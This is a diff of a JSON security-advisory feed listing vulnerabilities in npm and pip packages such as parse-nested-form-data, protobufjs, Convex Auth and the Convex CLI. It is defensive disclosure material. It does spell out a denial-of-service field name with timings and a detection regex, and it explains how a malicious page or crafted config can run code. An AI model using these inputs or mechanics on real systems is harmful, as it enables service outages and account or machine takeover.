@@ -1,5 +1,5 @@
 {
-  "generatedAt": "2026-12-14T03:11:35.661Z",
+  "generatedAt": "2026-12-14T18:22:13.631Z",
   "count": 1000,
   "advisories": [
     {
@@ -10802,6 +10802,46 @@
       "epss": 0.0106
     },
     {
+      "id": "CVE-2026-150447",
+      "ghsaId": "GHSA-27g4-8gfp-mm2j",
+      "cve": "CVE-2026-150447",
+      "cwe": "CWE-400",
+      "sev": "high",
+      "summary": "parse-nested-form-data vulnerable to denial of service via large array indices",
+      "description": "### Impact\n\nA single form field with a large array index in its name, such as `a[100000000]`, blocks the JavaScript event loop while `parseFormData` runs. The time grows with the index: about 1.4 s for `a[10000000]`, about 14 s for `a[100000000]`, and minutes for `a[4294967294]`. The field name is about 15 bytes, and several such fields add up.\n\nAny server that parses untrusted `FormData` with this library (for example a Remix or React Router action) can be made unresponsive by one unauthenticated request. All builds (CJS, ESM, UMD) are affected.\n\nAlso fixed in the same release: 200 000 ordered entries threw a `RangeError`, and indices above `4294967294` were silently dropped.\n\n### Patches\n\nFixed in **1.1.0**. Arrays are now compacted in time proportional to the number of entries, not to the largest index. An index above `4294967294` (the largest JavaScript array index) throws the new `InvalidPathError`.\n\n```sh\nnpm install parse-nested-form-data@^1.1.0\n```\n\n### Workarounds\n\nIf you can't upgrade, reject field names with long digit runs inside brackets before calling `parseFormData`, for example names that match `/\\[\\d{7,}\\]/`.\n\n### Details\n\n`parseFormData` stored each value at the given array index and then compacted every ordered array with `orderedArray.splice(0, orderedArray.length, ...orderedArray.flat(0))`. Both `flat(0)` and `splice` visit every slot up to the array's `length`, so one value at a huge index made a sparse array whose compaction took seconds to minutes. Spreading many values into `splice` also overflowed the call stack.\n\n### Credits\n\nReported by Zachariah Mithani (@zachariah-mithani, AploSec).",
+      "publishedAt": "2026-12-14T18:05:20Z",
+      "updatedAt": "2026-12-14T18:05:23Z",
+      "url": "https://github.com/advisories/GHSA-27g4-8gfp-mm2j",
+      "references": [
+        "https://github.com/milamer/parse-nested-form-data/security/advisories/GHSA-27g4-8gfp-mm2j",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-150447",
+        "https://github.com/milamer/parse-nested-form-data/commit/cd88e9e2f8ff087b6aff85904a581363fcc08834",
+        "https://github.com/milamer/parse-nested-form-data/blob/v1.0.1/src/index.ts#L527-L531",
+        "https://github.com/milamer/parse-nested-form-data/releases/tag/v1.1.0",
+        "https://www.vulncheck.com/advisories/parse-nested-form-data-from-1.0.0-before-1.1.0-inefficient-algorithmic-complexity-via-parseformdata",
+        "https://github.com/advisories/GHSA-27g4-8gfp-mm2j"
+      ],
+      "patchUrls": [
+        "https://github.com/milamer/parse-nested-form-data/commit/cd88e9e2f8ff087b6aff85904a581363fcc08834"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "parse-nested-form-data",
+          "ge": "1.0.0",
+          "lt": "1.1.0",
+          "id": "CVE-2026-150447",
+          "ghsaId": "GHSA-27g4-8gfp-mm2j",
+          "cve": "CVE-2026-150447",
+          "cwe": "CWE-400",
+          "sev": "high",
+          "note": "parse-nested-form-data vulnerable to denial of service via large array indices"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0105
+    },
+    {
       "id": "CVE-2026-63185",
       "ghsaId": "GHSA-f5rx-pv38-28f9",
       "cve": "CVE-2026-63185",
@@ -13596,6 +13636,76 @@
       "epss": 0.0088
     },
     {
+      "id": "CVE-2026-41242",
+      "ghsaId": "GHSA-xq3m-2v4x-88gg",
+      "cve": "CVE-2026-41242",
+      "cwe": "CWE-94",
+      "sev": "critical",
+      "summary": "protobufjs has an arbitrary code execution issue",
+      "description": "## Summary\n\nprotobufjs could execute generated JavaScript code derived from protobuf schema metadata. When loading a crafted JSON descriptor, schema-controlled type names and type references could reach runtime code generation without sufficient validation.\n\n## Impact\n\nAn attacker who can provide a malicious protobuf definition or JSON descriptor to an application may be able to execute arbitrary JavaScript in the context of the process using protobufjs.\n\nThis requires control over the protobuf schema or descriptor being loaded. Applications that only decode messages using trusted, application-defined schemas are not directly affected by this issue.\n\n## Preconditions\n\n- The application must allow an attacker to control or influence a protobuf definition or JSON descriptor.\n- The application must load that definition through protobufjs reflection APIs such as descriptor loading.\n- The affected generated-code path must be reached, for example by performing an operation on the loaded type.\n\n## Workarounds\n\nDo not load protobuf definitions or JSON descriptors from untrusted sources with affected versions. If untrusted schemas must be accepted, validate or restrict them before loading and run schema processing in an isolated environment.",
+      "publishedAt": "2026-04-16T22:34:57Z",
+      "updatedAt": "2026-11-04T17:14:43Z",
+      "url": "https://github.com/advisories/GHSA-xq3m-2v4x-88gg",
+      "references": [
+        "https://github.com/protobufjs/protobuf.js/security/advisories/GHSA-xq3m-2v4x-88gg",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-41242",
+        "https://github.com/protobufjs/protobuf.js/commit/535df444ac060243722ac5d672db205e5c531d75",
+        "https://github.com/protobufjs/protobuf.js/commit/ff7b2afef8754837cc6dc64c864cd111ab477956",
+        "https://github.com/protobufjs/protobuf.js/releases/tag/protobufjs-v7.5.5",
+        "https://github.com/protobufjs/protobuf.js/releases/tag/protobufjs-v8.0.1",
+        "https://github.com/protobufjs/protobuf.js/commit/086916b4a52c9f73ce88956edbb38fc902e54bbf",
+        "https://access.redhat.com/errata/RHSA-2026:21338",
+        "https://access.redhat.com/errata/RHSA-2026:24977",
+        "https://access.redhat.com/errata/RHSA-2026:26234",
+        "https://access.redhat.com/errata/RHSA-2026:37275",
+        "https://access.redhat.com/errata/RHSA-2026:62260"
+      ],
+      "patchUrls": [
+        "https://github.com/protobufjs/protobuf.js/commit/535df444ac060243722ac5d672db205e5c531d75",
+        "https://github.com/protobufjs/protobuf.js/commit/ff7b2afef8754837cc6dc64c864cd111ab477956",
+        "https://github.com/protobufjs/protobuf.js/commit/086916b4a52c9f73ce88956edbb38fc902e54bbf"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "protobufjs",
+          "ge": "8.0.0",
+          "lt": "8.0.1",
+          "id": "CVE-2026-41242",
+          "ghsaId": "GHSA-xq3m-2v4x-88gg",
+          "cve": "CVE-2026-41242",
+          "cwe": "CWE-94",
+          "sev": "critical",
+          "note": "protobufjs has an arbitrary code execution issue"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "protobufjs",
+          "ge": "7.0.0",
+          "lt": "7.5.5",
+          "id": "CVE-2026-41242",
+          "ghsaId": "GHSA-xq3m-2v4x-88gg",
+          "cve": "CVE-2026-41242",
+          "cwe": "CWE-94",
+          "sev": "critical",
+          "note": "protobufjs has an arbitrary code execution issue"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "protobufjs",
+          "lt": "6.11.6",
+          "id": "CVE-2026-41242",
+          "ghsaId": "GHSA-xq3m-2v4x-88gg",
+          "cve": "CVE-2026-41242",
+          "cwe": "CWE-94",
+          "sev": "critical",
+          "note": "protobufjs has an arbitrary code execution issue"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0088
+    },
+    {
       "id": "CVE-2026-145236",
       "ghsaId": "GHSA-7m6f-j3gp-2r53",
       "cve": "CVE-2026-145236",
@@ -14777,6 +14887,45 @@
       "epss": 0.0083
     },
     {
+      "id": "CVE-2022-21802",
+      "ghsaId": "GHSA-589f-c66p-hxr4",
+      "cve": "CVE-2022-21802",
+      "cwe": "CWE-79",
+      "sev": "medium",
+      "summary": "grapesjs before 0.19.5 vulnerable to Cross-site Scripting",
+      "description": "The package grapesjs before 0.19.5 is vulnerable to Cross-site Scripting (XSS) due to an improper sanitization of the class name in Selector Manager.",
+      "publishedAt": "2022-07-26T00:01:08Z",
+      "updatedAt": "2026-12-02T16:08:31Z",
+      "url": "https://github.com/advisories/GHSA-589f-c66p-hxr4",
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2022-21802",
+        "https://github.com/artf/grapesjs/issues/4411%23issuecomment-1167202709",
+        "https://github.com/artf/grapesjs/commit/13e85d152d486b968265c4b8017e8901e7d89ff3",
+        "https://github.com/artf/grapesjs/releases/tag/v0.19.5",
+        "https://security.snyk.io/vuln/SNYK-JAVA-ORGWEBJARSNPM-2936781",
+        "https://security.snyk.io/vuln/SNYK-JS-GRAPESJS-2935960",
+        "https://github.com/advisories/GHSA-589f-c66p-hxr4"
+      ],
+      "patchUrls": [
+        "https://github.com/artf/grapesjs/commit/13e85d152d486b968265c4b8017e8901e7d89ff3"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "grapesjs",
+          "lt": "0.19.5",
+          "id": "CVE-2022-21802",
+          "ghsaId": "GHSA-589f-c66p-hxr4",
+          "cve": "CVE-2022-21802",
+          "cwe": "CWE-79",
+          "sev": "medium",
+          "note": "grapesjs before 0.19.5 vulnerable to Cross-site Scripting"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0083
+    },
+    {
       "id": "CVE-2026-140235",
       "ghsaId": "GHSA-rgjp-p5j7-w36x",
       "cve": "CVE-2026-140235",
@@ -15183,76 +15332,6 @@
       "epss": 0.0082
     },
     {
-      "id": "CVE-2026-41242",
-      "ghsaId": "GHSA-xq3m-2v4x-88gg",
-      "cve": "CVE-2026-41242",
-      "cwe": "CWE-94",
-      "sev": "critical",
-      "summary": "protobufjs has an arbitrary code execution issue",
-      "description": "## Summary\n\nprotobufjs could execute generated JavaScript code derived from protobuf schema metadata. When loading a crafted JSON descriptor, schema-controlled type names and type references could reach runtime code generation without sufficient validation.\n\n## Impact\n\nAn attacker who can provide a malicious protobuf definition or JSON descriptor to an application may be able to execute arbitrary JavaScript in the context of the process using protobufjs.\n\nThis requires control over the protobuf schema or descriptor being loaded. Applications that only decode messages using trusted, application-defined schemas are not directly affected by this issue.\n\n## Preconditions\n\n- The application must allow an attacker to control or influence a protobuf definition or JSON descriptor.\n- The application must load that definition through protobufjs reflection APIs such as descriptor loading.\n- The affected generated-code path must be reached, for example by performing an operation on the loaded type.\n\n## Workarounds\n\nDo not load protobuf definitions or JSON descriptors from untrusted sources with affected versions. If untrusted schemas must be accepted, validate or restrict them before loading and run schema processing in an isolated environment.",
-      "publishedAt": "2026-04-16T22:34:57Z",
-      "updatedAt": "2026-11-04T17:14:43Z",
-      "url": "https://github.com/advisories/GHSA-xq3m-2v4x-88gg",
-      "references": [
-        "https://github.com/protobufjs/protobuf.js/security/advisories/GHSA-xq3m-2v4x-88gg",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-41242",
-        "https://github.com/protobufjs/protobuf.js/commit/535df444ac060243722ac5d672db205e5c531d75",
-        "https://github.com/protobufjs/protobuf.js/commit/ff7b2afef8754837cc6dc64c864cd111ab477956",
-        "https://github.com/protobufjs/protobuf.js/releases/tag/protobufjs-v7.5.5",
-        "https://github.com/protobufjs/protobuf.js/releases/tag/protobufjs-v8.0.1",
-        "https://github.com/protobufjs/protobuf.js/commit/086916b4a52c9f73ce88956edbb38fc902e54bbf",
-        "https://access.redhat.com/errata/RHSA-2026:21338",
-        "https://access.redhat.com/errata/RHSA-2026:24977",
-        "https://access.redhat.com/errata/RHSA-2026:26234",
-        "https://access.redhat.com/errata/RHSA-2026:37275",
-        "https://access.redhat.com/errata/RHSA-2026:62260"
-      ],
-      "patchUrls": [
-        "https://github.com/protobufjs/protobuf.js/commit/535df444ac060243722ac5d672db205e5c531d75",
-        "https://github.com/protobufjs/protobuf.js/commit/ff7b2afef8754837cc6dc64c864cd111ab477956",
-        "https://github.com/protobufjs/protobuf.js/commit/086916b4a52c9f73ce88956edbb38fc902e54bbf"
-      ],
-      "packages": [
-        {
-          "ecosystem": "npm",
-          "name": "protobufjs",
-          "ge": "8.0.0",
-          "lt": "8.0.1",
-          "id": "CVE-2026-41242",
-          "ghsaId": "GHSA-xq3m-2v4x-88gg",
-          "cve": "CVE-2026-41242",
-          "cwe": "CWE-94",
-          "sev": "critical",
-          "note": "protobufjs has an arbitrary code execution issue"
-        },
-        {
-          "ecosystem": "npm",
-          "name": "protobufjs",
-          "ge": "7.0.0",
-          "lt": "7.5.5",
-          "id": "CVE-2026-41242",
-          "ghsaId": "GHSA-xq3m-2v4x-88gg",
-          "cve": "CVE-2026-41242",
-          "cwe": "CWE-94",
-          "sev": "critical",
-          "note": "protobufjs has an arbitrary code execution issue"
-        },
-        {
-          "ecosystem": "npm",
-          "name": "protobufjs",
-          "lt": "6.11.6",
-          "id": "CVE-2026-41242",
-          "ghsaId": "GHSA-xq3m-2v4x-88gg",
-          "cve": "CVE-2026-41242",
-          "cwe": "CWE-94",
-          "sev": "critical",
-          "note": "protobufjs has an arbitrary code execution issue"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0082
-    },
-    {
       "id": "CVE-2026-144306",
       "ghsaId": "GHSA-c8pq-854x-25q2",
       "cve": "CVE-2026-144306",
@@ -15321,45 +15400,6 @@
           "cwe": "CWE-400",
           "sev": "high",
           "note": "node-tar PathReservations.getDirs() quadratic memory amplification via unbounded symlink linkpath depth — uncatchable OOM process kill"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0081
-    },
-    {
-      "id": "CVE-2022-21802",
-      "ghsaId": "GHSA-589f-c66p-hxr4",
-      "cve": "CVE-2022-21802",
-      "cwe": "CWE-79",
-      "sev": "medium",
-      "summary": "grapesjs before 0.19.5 vulnerable to Cross-site Scripting",
-      "description": "The package grapesjs before 0.19.5 is vulnerable to Cross-site Scripting (XSS) due to an improper sanitization of the class name in Selector Manager.",
-      "publishedAt": "2022-07-26T00:01:08Z",
-      "updatedAt": "2026-12-02T16:08:31Z",
-      "url": "https://github.com/advisories/GHSA-589f-c66p-hxr4",
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2022-21802",
-        "https://github.com/artf/grapesjs/issues/4411%23issuecomment-1167202709",
-        "https://github.com/artf/grapesjs/commit/13e85d152d486b968265c4b8017e8901e7d89ff3",
-        "https://github.com/artf/grapesjs/releases/tag/v0.19.5",
-        "https://security.snyk.io/vuln/SNYK-JAVA-ORGWEBJARSNPM-2936781",
-        "https://security.snyk.io/vuln/SNYK-JS-GRAPESJS-2935960",
-        "https://github.com/advisories/GHSA-589f-c66p-hxr4"
-      ],
-      "patchUrls": [
-        "https://github.com/artf/grapesjs/commit/13e85d152d486b968265c4b8017e8901e7d89ff3"
-      ],
-      "packages": [
-        {
-          "ecosystem": "npm",
-          "name": "grapesjs",
-          "lt": "0.19.5",
-          "id": "CVE-2022-21802",
-          "ghsaId": "GHSA-589f-c66p-hxr4",
-          "cve": "CVE-2022-21802",
-          "cwe": "CWE-79",
-          "sev": "medium",
-          "note": "grapesjs before 0.19.5 vulnerable to Cross-site Scripting"
         }
       ],
       "kev": false,
@@ -27242,6 +27282,44 @@
       ],
       "kev": false,
       "epss": 0.0054
+    },
+    {
+      "id": "CVE-2024-7044",
+      "ghsaId": "GHSA-j274-m559-cj4j",
+      "cve": "CVE-2024-7044",
+      "cwe": "CWE-79",
+      "sev": "medium",
+      "summary": "Open WebUI Vulnerable to Cross-Site Scripting (XSS) via Chat File Upload",
+      "description": "A Stored Cross-Site Scripting (XSS) vulnerability exists in the chat file upload functionality of open-webui/open-webui version 0.3.8. An attacker can inject malicious content into a file, which, when accessed by a victim through a URL or shared chat, executes JavaScript in the victim's browser. This can lead to user data theft, session hijacking, malware distribution, and phishing attacks.",
+      "publishedAt": "2025-03-20T12:32:45Z",
+      "updatedAt": "2026-12-14T16:18:22Z",
+      "url": "https://github.com/advisories/GHSA-j274-m559-cj4j",
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2024-7044",
+        "https://huntr.com/bounties/c25a885c-d6e2-4169-9ee8-4d33bcbb5ef6",
+        "https://github.com/open-webui/open-webui/commit/0da0e12096cc771ce4359c163e03c5a754d95c5e",
+        "https://github.com/pypa/advisory-database/tree/main/vulns/open-webui/PYSEC-2026-1736.yaml",
+        "https://pypi.org/project/open-webui",
+        "https://github.com/advisories/GHSA-j274-m559-cj4j"
+      ],
+      "patchUrls": [
+        "https://github.com/open-webui/open-webui/commit/0da0e12096cc771ce4359c163e03c5a754d95c5e"
+      ],
+      "packages": [
+        {
+          "ecosystem": "pip",
+          "name": "open-webui",
+          "lt": "0.3.33",
+          "id": "CVE-2024-7044",
+          "ghsaId": "GHSA-j274-m559-cj4j",
+          "cve": "CVE-2024-7044",
+          "cwe": "CWE-79",
+          "sev": "medium",
+          "note": "Open WebUI Vulnerable to Cross-Site Scripting (XSS) via Chat File Upload"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0053
     },
     {
       "id": "CVE-2026-77515",
@@ -51208,6 +51286,225 @@
       "epss": 0.0007
     },
     {
+      "id": "GHSA-rxmq-gmrf-5fpx",
+      "ghsaId": "GHSA-rxmq-gmrf-5fpx",
+      "cve": null,
+      "cwe": "CWE-407",
+      "sev": "high",
+      "summary": "Duplicate Advisory: Unbounded array index in field names causes event loop DoS",
+      "description": "### Duplicate Advisory\nThis advisory has been withdrawn because it is a duplicate of GHSA-27g4-8gfp-mm2j. This link is maintained to preserve external references.\n\n### Original Description\nparse-nested-form-data from 1.0.0 before 1.1.0 contains an inefficient algorithmic complexity vulnerability in parseFormData that allows unauthenticated remote attackers to block the Node.js event loop. Attackers can submit a form field name with a large array index, forcing sparse array compaction via flat and splice to stall the server and deny service.",
+      "publishedAt": "2026-12-11T21:32:55Z",
+      "updatedAt": "2026-12-14T18:00:28Z",
+      "url": "https://github.com/advisories/GHSA-rxmq-gmrf-5fpx",
+      "references": [
+        "https://github.com/milamer/parse-nested-form-data/security/advisories/GHSA-27g4-8gfp-mm2j",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-150447",
+        "https://github.com/milamer/parse-nested-form-data/commit/cd88e9e2f8ff087b6aff85904a581363fcc08834",
+        "https://github.com/milamer/parse-nested-form-data/blob/v1.0.1/src/index.ts#L527-L531",
+        "https://github.com/milamer/parse-nested-form-data/releases/tag/v1.1.0",
+        "https://www.vulncheck.com/advisories/parse-nested-form-data-from-1.0.0-before-1.1.0-inefficient-algorithmic-complexity-via-parseformdata",
+        "https://github.com/advisories/GHSA-rxmq-gmrf-5fpx"
+      ],
+      "patchUrls": [
+        "https://github.com/milamer/parse-nested-form-data/commit/cd88e9e2f8ff087b6aff85904a581363fcc08834"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "parse-nested-form-data",
+          "lt": "1.1.0",
+          "id": "GHSA-rxmq-gmrf-5fpx",
+          "ghsaId": "GHSA-rxmq-gmrf-5fpx",
+          "cwe": "CWE-407",
+          "sev": "high",
+          "note": "Duplicate Advisory: Unbounded array index in field names causes event loop DoS"
+        }
+      ],
+      "kev": false,
+      "epss": 0
+    },
+    {
+      "id": "GHSA-v5f6-vr9p-5pr6",
+      "ghsaId": "GHSA-v5f6-vr9p-5pr6",
+      "cve": null,
+      "cwe": "CWE-287",
+      "sev": "critical",
+      "summary": "Convex Auth v1: Account takeover with phone sign-in",
+      "description": "### Summary\n\nIn `@convex-dev/auth` before 0.0.99, an unauthenticated attacker can take over existing user accounts in apps that use a phone (SMS) sign-in provider.\n\nConvex rolled out a temporary server-side fix to all Convex cloud deployments that applies the fix at runtime. Self-hosted and local deployments do not receive it.\n\n**Convex strongly recommends that all users of Convex Auth v1 update to `@convex-dev/auth@0.0.99` (or newer).**\n\n### Impact\n\nAn attacker without an account can sign in as another user of the app, and get full access to that user's account. Users who sign in with a phone number are at risk.\n\nThis happens when:\n- The Convex deployment uses a vulnerable (< 0.0.99) version of `@convex-dev/auth`\n- AND the app configures a phone sign-in provider (a provider with `type: \"phone\"`, for example an SMS one-time code provider built on Twilio)\n\nA variant of the bug also lets an attacker add any phone number to their own account as verified, without having access to that number.\n\nNot affected:\n- Apps that don't configure a phone sign-in provider\n- `@convex-dev/auth` 2.x, which does not support phone login methods yet\n\nImpact by deployment type:\n- **Convex cloud deployments** (managed by Convex): protected by a best-effort server-side fix since 2026-12-02 (see below). Updating is still strongly recommended.\n- **[Self-hosted deployments](https://docs.convex.dev/self-hosting)** and **[local deployments](https://docs.convex.dev/cli/local-deployments)**: not protected until you update.\n\n### Remediation and mitigation\n\n**Convex strongly recommends that all users of Convex Auth v1 update to `@convex-dev/auth@0.0.99` (or newer).** This update fixes the root issue and contains no breaking changes. It also fixes [GHSA-8294-qrgq-r2pw](https://github.com/convex/convex-auth/security/advisories/GHSA-8294-qrgq-r2pw).\n\n```sh\nnpm install @convex-dev/auth@^0.0.99\n```\n\n#### Mitigation\nConvex rolled out a temporary server-side fix to all Convex cloud deployments: on 2026-12-01 for the Free, Starter and Professional plans, and on 2026-12-02 for the Business and Enterprise plans. It applies the same fix as `@convex-dev/auth@0.0.99` at runtime, without requiring a redeploy.\n\nThis mitigation is best-effort. It detects the vulnerable code by recognizing the patterns found in released versions of `@convex-dev/auth` as they are bundled by the Convex CLI. We have tested it against as many combinations of versions as we could, but we cannot guarantee it covers every one. In ",
+      "publishedAt": "2026-12-14T16:22:22Z",
+      "updatedAt": "2026-12-14T16:22:27Z",
+      "url": "https://github.com/advisories/GHSA-v5f6-vr9p-5pr6",
+      "references": [
+        "https://github.com/convex/convex-auth/security/advisories/GHSA-v5f6-vr9p-5pr6",
+        "https://github.com/convex/convex-auth/commit/2e0457bda73380a97dd950596d1961a1fb5bd121",
+        "https://github.com/convex/convex-auth/commit/a0474d3b8fa2757fb2c24915603e65aaea94c88a",
+        "https://github.com/convex/convex-auth/releases/tag/v0.0.99",
+        "https://github.com/advisories/GHSA-v5f6-vr9p-5pr6"
+      ],
+      "patchUrls": [
+        "https://github.com/convex/convex-auth/commit/2e0457bda73380a97dd950596d1961a1fb5bd121",
+        "https://github.com/convex/convex-auth/commit/a0474d3b8fa2757fb2c24915603e65aaea94c88a"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "@convex-dev/auth",
+          "lt": "0.0.99",
+          "id": "GHSA-v5f6-vr9p-5pr6",
+          "ghsaId": "GHSA-v5f6-vr9p-5pr6",
+          "cwe": "CWE-287",
+          "sev": "critical",
+          "note": "Convex Auth v1: Account takeover with phone sign-in"
+        }
+      ],
+      "kev": false,
+      "epss": 0
+    },
+    {
+      "id": "GHSA-8294-qrgq-r2pw",
+      "ghsaId": "GHSA-8294-qrgq-r2pw",
+      "cve": null,
+      "cwe": "CWE-307",
+      "sev": "critical",
+      "summary": "Convex Auth v1: Password brute force bypassing the sign-in rate limit",
+      "description": "### Summary\n\n**Convex  strongly recommends Convex Auth v1 users to update to `@convex-dev/auth@0.0.99` or later.**\n\n`@convex-dev/auth` up to 0.0.98 does not apply its failed sign-in rate limit to every path that checks a password. An unauthenticated attacker who knows the email of an account can guess its password without a limit, even when the account is locked after failed sign-ins. A correct guess signs the attacker in as that user.\n\nThis affects every application that uses a password-based provider. Accounts with weak or reused passwords are at most risk.\n\n### Impact\nAccount takeover of users of the application, through password guessing. The attacker can read and change everything that the user can.\n\nThis happens when:\n- The application uses `@convex-dev/auth` < 0.0.99.\n- AND it uses a password-based provider: the built-in `Password` provider, or a custom provider (built on `ConvexCredentials`) that checks passwords.\n- AND the attacker knows the email (or account ID) of the target account.\n\nNot affected:\n- Convex Auth v2 (`@convex-dev/auth` 2.0.0 and later)\n- Applications that only use OAuth, OIDC, `Anonymous`, or email/phone OTP sign-in.\n\nThe vulnerable code runs inside the application's own Convex deployment, so Convex cloud, self-hosted and local deployments are affected in the same way.\n\n### Remediation and mitigation\nUpgrade to `@convex-dev/auth@0.0.99` or later and redeploy. This update has no breaking changes.\n\nConvex is not aware of any exploitation of this issue in the wild. Exploiting it requires a large number of calls to the `auth:signIn` action. If your deployment's function call volume shows no unusual spike of `auth:signIn` calls, it is unlikely that it was exploited.",
+      "publishedAt": "2026-12-14T16:20:54Z",
+      "updatedAt": "2026-12-14T16:20:57Z",
+      "url": "https://github.com/advisories/GHSA-8294-qrgq-r2pw",
+      "references": [
+        "https://github.com/convex/convex-auth/security/advisories/GHSA-8294-qrgq-r2pw",
+        "https://github.com/convex/convex-auth/commit/03d0d726b0176276b5ac77a67db979a959a3e095",
+        "https://github.com/convex/convex-auth/commit/2e0457bda73380a97dd950596d1961a1fb5bd121",
+        "https://github.com/convex/convex-auth/releases/tag/v0.0.99",
+        "https://github.com/advisories/GHSA-8294-qrgq-r2pw"
+      ],
+      "patchUrls": [
+        "https://github.com/convex/convex-auth/commit/03d0d726b0176276b5ac77a67db979a959a3e095",
+        "https://github.com/convex/convex-auth/commit/2e0457bda73380a97dd950596d1961a1fb5bd121"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "@convex-dev/auth",
+          "lt": "0.0.99",
+          "id": "GHSA-8294-qrgq-r2pw",
+          "ghsaId": "GHSA-8294-qrgq-r2pw",
+          "cwe": "CWE-307",
+          "sev": "critical",
+          "note": "Convex Auth v1: Password brute force bypassing the sign-in rate limit"
+        }
+      ],
+      "kev": false,
+      "epss": 0
+    },
+    {
+      "id": "GHSA-x7w9-v9f4-288p",
+      "ghsaId": "GHSA-x7w9-v9f4-288p",
+      "cve": null,
+      "cwe": "CWE-321",
+      "sev": "high",
+      "summary": "Convex CLI hardcoded local deployment secret enables code execution via malicious websites",
+      "description": "## Summary\n**Fix: in each project that uses a local deployment, update to `convex@1.41.0` or later, then run `npx convex dev` before using the local deployment again.**\n\nBefore `convex@1.41.0`, the Convex CLI started every local deployment with the same hardcoded instance secret. Anyone could use it to create a valid admin key. Because the local backend accepts cross-origin requests from any website, a malicious page visited while a local deployment runs could deploy code to it with that admin key, and run it on the developer's computer.\n\nThis affects [local deployments](https://docs.convex.dev/cli/local-deployments): dev deployments that the Convex CLI runs on your computer while you are logged in to Convex, for example with `npx convex dev --local` or `npx convex deployment create local`. Other ways of using Convex are not affected (see Impact).\n\n**Convex  strongly recommends updating to `convex@1.41.0` or later.**\n\n## Details\nAdmin keys of a Convex backend are derived from its instance secret. Before 1.41.0, the CLI passed the same constant secret to every local backend it started:\n\nhttps://github.com/convex/convex-backend/blob/be1b92660f78cf0d139e59d3a9b19ec21f29d80e/npm-packages/convex/src/cli/lib/localDeployment/utils.ts#L103-L104\n\nhttps://github.com/convex/convex-backend/blob/be1b92660f78cf0d139e59d3a9b19ec21f29d80e/npm-packages/convex/src/cli/lib/localDeployment/run.ts#L427\n\nThis secret is in the public source code of the `convex` package. An admin key is valid when it is encrypted with the instance secret and names the right deployment. The backend returns its deployment name to unauthenticated requests (`GET /instance_name`), so anyone can create an admin key for any running local deployment.\n\nThe backend accepts cross-origin requests from any origin, with any headers, because browsers talk to it directly:\n\nhttps://github.com/convex/convex-backend/blob/be1b92660f78cf0d139e59d3a9b19ec21f29d80e/crates/local_backend/src/router.rs#L593-L606\n\nSo a script on any website can send authenticated admin requests to `http://127.0.0.1:3210` (the default port of a local deployment). With an admin key, it can push functions, including a Node.js action, and run them. Node.js actions of local deployments run on the developer's machine as the user who runs the CLI.\n\n### Fix\nSince `convex@1.41.0` (https://github.com/convex/convex-backend/commit/58a14389d5752cc9c3303f6fe71a1d942453c821), the CLI generates a random instance secret for each local deployment. When it s",
+      "publishedAt": "2026-12-14T16:17:11Z",
+      "updatedAt": "2026-12-14T16:18:28Z",
+      "url": "https://github.com/advisories/GHSA-x7w9-v9f4-288p",
+      "references": [
+        "https://github.com/convex/convex-backend/security/advisories/GHSA-x7w9-v9f4-288p",
+        "https://github.com/convex/convex-backend/commit/58a14389d5752cc9c3303f6fe71a1d942453c821",
+        "https://github.com/advisories/GHSA-x7w9-v9f4-288p"
+      ],
+      "patchUrls": [
+        "https://github.com/convex/convex-backend/commit/58a14389d5752cc9c3303f6fe71a1d942453c821"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "convex",
+          "ge": "1.15.0",
+          "lt": "1.41.0",
+          "id": "GHSA-x7w9-v9f4-288p",
+          "ghsaId": "GHSA-x7w9-v9f4-288p",
+          "cwe": "CWE-321",
+          "sev": "high",
+          "note": "Convex CLI hardcoded local deployment secret enables code execution via malicious websites"
+        }
+      ],
+      "kev": false,
+      "epss": 0
+    },
+    {
+      "id": "GHSA-9mw5-7p28-rvv4",
+      "ghsaId": "GHSA-9mw5-7p28-rvv4",
+      "cve": null,
+      "cwe": "CWE-23",
+      "sev": "medium",
+      "summary": "Convex CLI improperly validates local deployment backend versions",
+      "description": "## Summary\n\n**Fix: upgrade to `convex@1.48.0` or later.**\n\nIn `convex` 1.32.0 through 1.47.x, the Convex CLI used the `backendVersion` field of a local deployment's `config.json` without validating it. Since 1.32.0, that file lives inside the project, at `.convex/local/default/config.json`. A crafted value makes the CLI:\n- download an executable from any GitHub release and run it, or\n- recursively delete a directory outside the CLI's cache, such as your home directory.\n\nAn attacker only needs to get you to run Convex CLI commands in a project they control, such as a repository you clone, a template, or a pull request you check out. This affects [local deployments](https://docs.convex.dev/cli/local-deployments), including [anonymous deployments](https://docs.convex.dev/cli/local-deployments#anonymous-development) and [agent mode](https://docs.convex.dev/cli/agent-mode). The code runs with your user's permissions.\n\nConvex cloud deployments and the backend itself are not affected. The bug is only in the CLI on the developer's machine.\n\n## Details\n\n### Where the version comes from\nLocal and anonymous deployments store their settings in `config.json`, including `backendVersion`: the release of the local backend binary the deployment runs. Commit [`bd89b45`](https://github.com/convex/convex-backend/commit/bd89b45b7de34669cb9bdae2c51f82cb7cf7b348) (released in `convex@1.32.0`) moved this file from `~/.convex/` into the project at `.convex/local/default/config.json`, so each clone or worktree gets its own deployment. From then on, the contents of a project directory controlled this value. The CLI writes a `.convex/.gitignore` that ignores the directory, but only when that file is missing, and a malicious repository can commit both files anyway.\n\nThe CLI reads `backendVersion` when it starts the deployment's binary:\n- One-off commands that need the backend (`npx convex run`, `npx convex env`, `npx convex codegen` and the usage limit commands) start a temporary backend when none is running. They use the stored 